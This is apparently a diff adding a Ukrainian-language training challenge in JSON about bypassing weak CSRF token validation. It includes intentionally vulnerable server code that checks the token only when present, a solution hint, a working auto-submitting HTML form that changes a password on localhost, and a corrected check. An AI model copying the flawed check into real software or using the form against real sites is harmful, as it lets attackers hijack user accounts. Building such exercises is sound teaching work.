@@ -1,0 +1,24 @@
+{
+  "id": "csrf-token-bypass",
+  "title": "CSRF: Обхід слабкої валідації токена",
+  "description": "Знайдіть та експлуатуйте слабкість у реалізації CSRF токенів",
+  "difficulty": "Середній",
+  "category": "Cross-Site Request Forgery",
+  "task": "Додаток використовує CSRF токени, але реалізація має вразливість. Токен перевіряється тільки якщо він присутній у запиті. Створіть експлойт, який обходить цей захист.",
+  "goal": "Успішно виконати CSRF атаку, обійшовши валідацію токенів",
+  "hint": "Якщо токен перевіряється тільки коли присутній, що станеться якщо його взагалі не відправляти? Спробуйте видалити параметр csrf_token з запиту.",
+  "solution_approach": "Створіть форму БЕЗ поля csrf_token - сервер не буде перевіряти токен, якщо його немає",
+  "validation": {
+    "type": "csrf_with_bypass",
+    "check": "action_completed_without_token"
+  },
+  "vulnerability_type": "Conditional CSRF token validation",
+  "code_snippet": {
+    "language": "javascript",
+    "vulnerable_code": "if (req.body.csrf_token && req.body.csrf_token !== req.session.csrf_token) {\n  return res.status(403).send('Invalid CSRF token');\n}\n// Продовження обробки запиту..."
+  },
+  "exploit_code": {
+    "html": "<html>\n  <body>\n    <form id='csrf' action='http://localhost:8000/change-password' method='POST'>\n      <!-- Без поля csrf_token! -->\n      <input type='hidden' name='new_password' value='hacked123'>\n    </form>\n    <script>document.getElementById('csrf').submit();</script>\n  </body>\n</html>"
+  },
+  "lesson": "Завжди вимагайте CSRF токен, навіть якщо він відсутній. Правильна валідація: if (!req.body.csrf_token || req.body.csrf_token !== req.session.csrf_token)"
+}
